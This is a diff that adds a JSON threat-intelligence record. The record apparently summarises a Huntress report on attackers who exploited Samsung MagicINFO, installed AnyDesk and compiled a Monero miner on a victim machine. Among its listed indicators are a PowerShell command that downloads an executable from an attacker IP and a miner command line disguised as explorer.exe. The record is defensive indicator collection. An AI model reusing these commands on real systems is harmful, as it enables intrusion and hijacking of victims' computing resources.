@@ -1,0 +1,45 @@
+{
+ "id": "2026-09-24-huntress-the-not-so-silent-miner-threat-actor-compiles-cryptominer-on",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "The Not So Silent Miner: Threat Actor Compiles Cryptominer on the Endpoint",
+ "url": "https://www.huntress.com/blog/threat-actor-compiles-cryptominer",
+ "published": "2026-09-24",
+ "summary": "Threat actors exploited Samsung MagicINFO to install AnyDesk, disable Defender, and compile a Monero miner directly on a victim endpoint. Learn the detection signals.",
+ "techniques": [],
+ "cves": [
+  "CVE-2025-4632",
+  "CVE-2024-7399",
+  "CVE-2026-105133",
+  "CVE-2026-105134"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe",
+   "section": "(Multiple) AnyDesk Install Attempts"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\AnyDesk.exe",
+   "section": "(Multiple) AnyDesk Install Attempts"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe /c powershell -c Invoke-WebRequest -Uri \"\"http://194.87.89.30:8899/anydesk.exe\"\" -OutFile \"\"C:\\ProgramData\\AnyDesk.exe\"\" 2>&",
+   "section": "(Multiple) AnyDesk Install Attempts"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\explorer.exe --cinit-find-x -B --algo=\"rx/0\" --asm=auto --cpu-memory-pool=1 --randomx-mode=auto --randomx-no-rdmsr --cuda-bfactor-hint=12 --cuda-bsleep-hint=100 --url=auto.c3pool.org:19999 --user=[REDACTED] --pass=186605 --cpu-max-threads-hint=100 --cinit-idle-wait=5 --cinit-idle-cpu=100",
+   "program": "explorer.exe",
+   "truncated": true,
+   "section": "Compiling the cryptominer"
+  }
+ ]
+}
